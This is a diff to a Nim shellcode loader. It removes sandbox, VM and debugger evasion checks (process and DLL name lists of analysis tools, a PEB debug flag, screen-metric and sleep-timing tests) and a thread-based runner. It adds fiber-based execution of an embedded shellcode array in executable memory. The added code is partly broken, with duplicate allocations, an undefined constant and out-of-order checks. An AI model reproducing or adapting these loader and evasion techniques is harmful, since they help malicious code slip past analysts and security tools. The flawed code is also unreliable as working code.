@@ -33,197 +33,49 @@ var shellcode: array[322, byte] = [
 0x65,0x42,0x6f,0x78,0x00,0x75,0x73,0x65,0x72,0x33,0x32,0x2e,
 0x64,0x6c,0x6c,0x00]
 
-proc isProcessRunning(target: string): bool=
-  var pe : PROCESSENTRY32
-  pe.dwsize = sizeof(PROCESSENTRY32).DWORD
-  let snapshot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS,0)
-
-  if snapshot == INVALID_HANDLE_VALUE:
-    return false
-
-  var hasEntry = Process32First(snapshot,addr pe)
-
-  while hasEntry:
-    let procName = $cast[cstring](addr pe.szExeFile[0])
-    if procName == target:
-      CloseHandle(snapshot)
-      return true
-    hasEntry = Process32Next(snapshot,addr pe)
-    CloseHandle(snapshot)
-  return false
-
-proc is_system_metric_normal(): bool =
-  var suspicious_score = 0
-
-  let mouseButtons = GetSystemMetrics(SM_CMOUSEBUTTONS)
-  let sceenNumber = GetSystemMetrics(SM_CMONITORS)
-  let widthDesktopSize = GetSystemMetrics(SM_CXVIRTUALSCREEN)
-  let heightDesktopSize = GetSystemMetrics(SM_CYVIRTUALSCREEN)
-  let debug = GetSystemMetrics(SM_DEBUG)
-
-  if mouseButtons == 0:
-    echo "hello from sandbox"
-    quit(0)
-
-  if debug == 1:
-    suspicious_score.inc()
-
-  if mouseButtons > 5:
-    suspicious_score.inc()
-
-  if sceenNumber == 1:
-    suspicious_score.inc()
-
-  if (widthDesktopSize == 1024 and heightDesktopSize == 768) or (widthDesktopSize == 1280 and heightDesktopSize == 1024):
-    suspicious_score.inc()
-
-  if suspicious_score >= 3:
-    echo "suspicious score > 2"
-    quit(0)
-    
-    return false
-  echo mouseButtons
-  echo sceenNumber
-  echo widthDesktopSize
-  echo heightDesktopSize
-  return true
-
-proc is_debbuging_process_present():bool=
-
-  let procs = [
-  "ollydbg.exe",          # OllyDbg (Débogueur 32-bit)
-  "x64dbg.exe",           # x64dbg (Débogueur 64-bit)
-  "x32dbg.exe",           # x32dbg (Version 32-bit de x64dbg)
-  "immdbg.exe",           # Immunity Debugger
-  "windbg.exe",           # WinDbg (Microsoft Debugger)
-  "devenv.exe",           # Visual Studio Debugger
-  "vsdbg.exe",            # Visual Studio Debugger (Debugger pour .NET Core)
-  "idag.exe",             # IDA Pro (Outil d'ingénierie inverse)
-  "idaq.exe",             # IDA Pro (Version 64-bit)
-  "procdump.exe",         # ProcDump (Outil de capture de dump pour le débogage)
-  "immunitydbg.exe",      # Immunity Debugger (Autre version)
-  "sandboxie.exe",        # Sandboxie (Outil de sandboxing populaire)
-  "SandboxieD.exe",       # Sandboxie (Démon du service Sandboxie)
-  "vmware.exe",           # VMware (Machine virtuelle)
-  "vmware-vmx.exe",       # VMware (Processus de la machine virtuelle)
-  "VirtualBox.exe",       # VirtualBox (Machine virtuelle)
-  "VBoxHeadless.exe",     # VirtualBox (Mode sans tête pour exécution dans VM)
-  "VBoxSVC.exe",          # VirtualBox (Service de VirtualBox)
-  "VBoxService.exe",      # VirtualBox (Service de la machine virtuelle)
-  "cuckoo.py",            # Cuckoo Sandbox (outil d'analyse automatisée de malwares)
-  "cuckoo.exe",           # Cuckoo Sandbox (Exécutable sur Windows)
-  "fireeye.exe",          # FireEye (Solution de sécurité, analyse de malwares)
-  "detox.exe",            # Detox (Outil d'analyse de malware dans certaines sandboxes)
-  "WindowsSandbox.exe"    # Windows Sandbox (Sandboxing native sur Windows)
-  ]
-
-  for proc_name in procs:
-    if isProcessRunning(proc_name):
-      return true
-  return false
-
-proc is_debbuging_dll_present():bool =
-
-  let dlls = [
-  "ollydbg.dll",        
-  "x64dbg.dll",
-  "dbghelp.dll",     
-  "ida.dll",         
-  "idag.exe",        
-  "immunitydbg.dll", 
-  "ghidra.dll",      
-  "x32dbg.dll",
-  "avastui.dll",     
-  "kaspersky_filter.dll",   
-  "peid.dll",        
-  "ollydbg.dll",   
-  "vmware.dll",      
-  "vmhgfs.dll",      
-  "VBoxRT.dll",      
-  "VBoxUVM.dll"      
-  ]
+proc fiberTrampoline(param: pointer) {.stdcall.} =
+  let sc = cast[proc () {.cdecl.}](param)
+  sc()
 
 
-  for dll in dlls:
-    if GetModuleHandle(dll) != 0 :
-      return true
-  return false
-
-proc is_debbuging_check_PEB():bool {.asmNoStackFrame} =
-    asm """
-    .intel_syntax noprefix
-    mov rax, gs:[0x60]
-    movzx rax, byte ptr [rax+2]
-		.att_syntax
-    ret
-    """
+proc fiber_execute_shellcode() =
+  let mem = VirtualAlloc(nil, shellcode.len, MEM_COMMIT, PAGE_EXECUTE_READWRITE)
+  let MasterFiber = ConvertThreadToFiber(NULL)
+  let vAlloc = VirtualAlloc(NULL, cast[SIZE_T](shellcode.len), MEM_COMMIT, PAGE_EXECUTE_READ_WRITE)
+  var bytesWritten: SIZE_T
+  let pHandle = GetCurrentProcess()
+  WriteProcessMemory( pHandle, vAlloc, unsafeaddr shellcode, cast[SIZE_T](shellcode.len), addr bytesWritten)
+  let xFiber = CreateFiber(0, cast[LPFIBER_START_ROUTINE](vAlloc), NULL)
+  SwitchToFiber(xFiber)
 
 
-proc check_debbuging():bool=
-  var is_debbuging: bool
+  if mem == nil:
+    echo "no allocated memory"
+    return
 
-  if (is_debbuging_check_PEB()):
-    echo "you need to go deeper"
-    quit(0)
-  else :
-    echo "not debug"
-  if is_debbuging_dll_present():
-    echo "you need to go deeper"
-    quit(0)
-
-  if not is_system_metric_normal():
-    echo "sandbox flag"
+  copyMem(mem, shellcode[0].addr, shellcode.len)
 
 
-  if is_debbuging_process_present():
-    echo "sandbox or anti debug flag"
-    quit(0)
-  echo "est"
-  return true
+  let memFiber = ConvertThreadToFiber(nil)
+  if memFiber == nil:
+    echo "error when converting thread to fiber"
+    discard VirtualFree(mem, 0, MEM_RELEASE)
+    return
+
+
+  let newFiber = CreateFiber(0, cast[LPFIBER_START_ROUTINE](fiberTrampoline), mem)
+  if newFiber == nil:
+    echo "error when creating fiber"
+    discard ConvertFiberToThread()
+    discard VirtualFree(mem, 0, MEM_RELEASE)
+    return
+
+  SwitchToFiber(newFiber)
+
+ 
 
 proc Main() =
-  let time_to_wait = 2.0
-  let start = epochTime()
-  sleep(int(time_to_wait * 1000))
-  let now = epochTime()
-  if now - start < time_to_wait:
-    quit(0)
-  discard check_debbuging()
-  let processId = GetCurrentProcessId()
-  echo "Current process ID: ", processId
-  
-  # Allouer mémoire
-  var allocated: LPVOID = VirtualAlloc(nil, shellcode.len, MEM_COMMIT, PAGE_READWRITE)
-  # Copier le shellcode obfusqué
-  copyMem(allocated, unsafeAddr shellcode[0], shellcode.len)
-  
-  var oldProtect: DWORD
-  
-  discard VirtualProtect(allocated , cast[SIZE_T](shellcode.len), 
-                         PAGE_EXECUTE_READ, addr oldProtect)
-  
-  # Créer le thread
-  var threadId: DWORD
-  let thread = CreateThread(
-    nil,
-    0,
-    cast[LPTHREAD_START_ROUTINE](allocated),
-    nil,
-    0,
-    addr threadId
-  )
-  
-  if thread == 0:
-    echo "Thread creation failed"
-    discard VirtualFree(allocated, 0, MEM_RELEASE)
-    return
-  
-  echo "Thread created with ID: ", threadId
-  discard WaitForSingleObject(thread, INFINITE)
-  discard CloseHandle(thread)
-  
-  # Nettoyer
-  discard VirtualFree(allocated, 0, MEM_RELEASE)
+  fiber_execute_shellcode()
 
 when isMainModule:
   Main()
